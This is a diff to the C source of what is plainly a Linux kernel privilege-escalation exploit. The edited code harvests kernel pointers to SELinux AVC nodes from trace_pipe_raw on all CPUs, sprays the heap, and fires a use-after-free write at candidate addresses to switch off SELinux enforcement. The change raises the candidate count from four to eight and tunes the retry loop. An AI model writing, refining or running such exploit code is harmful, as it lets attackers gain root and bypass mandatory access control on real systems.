@@ -1714,13 +1714,14 @@ static int wait_child_main(void) {
             if (tb) {
                 /* Read trace_pipe_raw from all CPUs (--cpu 0-7):
                  * avc_node may be allocated on any CPU. */
-                for (int _rc = 0; _rc < 8 && ncand == 0; _rc++) {
+                for (int _rc = 0; _rc < 8 && ncand < AVC_MAX_CAND; _rc++) {
                     long tn = trace_read_cpu(_rc, tb, TRACE_BUF_BYTES);
                     if (tn > 0 && post_enf == 1) {
                         int _n = trace_avc_ptrs(tb, (size_t)tn,
                                                 (int)getpid(),
-                                                cand, AVC_MAX_CAND);
-                        if (_n > ncand) ncand = _n;
+                                                cand + ncand,
+                                                AVC_MAX_CAND - ncand);
+                        if (_n > 0) ncand += _n;
                     }
                 }
                 free(tb);
@@ -1734,7 +1735,7 @@ b_report:
             printf("\n");
             {
                 struct {
-                    uint64_t cand[4];
+                    uint64_t cand[8];
                     uint32_t ncand;
                     uint32_t open_ok;
                     uint32_t oerr;
@@ -1742,7 +1743,7 @@ b_report:
                     uint32_t pre_enf;
                     uint32_t post_enf;
                 } rb;
-                int rep_n = ncand > 4 ? 4 : ncand;
+                int rep_n = ncand > 8 ? 8 : ncand;
 
                 memset(&rb, 0, sizeof(rb));
                 for (int k = 0; k < rep_n; k++)
@@ -2238,7 +2239,7 @@ int main(int argc, char **argv) {
     spray_drain();
     for (int round = 0; round < 4 && !avc_ok; round++) {
         struct {
-            uint64_t cand[4];
+            uint64_t cand[8];
             uint32_t ncand;
             uint32_t open_ok;
             uint32_t oerr;
@@ -2256,7 +2257,7 @@ int main(int argc, char **argv) {
         printf("[*] avc: round %d pre=%u open=%u errno=%u fsuid=%u "
                "post=%d candidates=%u", round + 1, rb.pre_enf, rb.open_ok,
                rb.oerr, rb.fsuid, (int)rb.post_enf, rb.ncand);
-        for (unsigned k = 0; k < rb.ncand && k < 4; k++)
+        for (unsigned k = 0; k < rb.ncand && k < 8; k++)
             printf(" %#llx", (unsigned long long)rb.cand[k]);
         printf("\n");
         if (!rb.open_ok) {
@@ -2277,9 +2278,9 @@ int main(int argc, char **argv) {
         /* Newest candidate first: security:setenforce is checked after
          * the (prewarmed) open/file decisions.  One real sweep only; a
          * failed sweep stops instead of blindly re-firing. */
-        for (int ci = (int)(rb.ncand > 4 ? 4 : rb.ncand) - 1;
+        for (int ci = (int)(rb.ncand > 8 ? 8 : rb.ncand) - 1;
              ci >= 0 && !avc_ok; ci--) {
-            for (int t = 0; t < 4 && !avc_ok; t++) {
+            for (int t = 0; t < 2 && !avc_ok; t++) {
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
                 spray_drain();
                 usleep(50000);
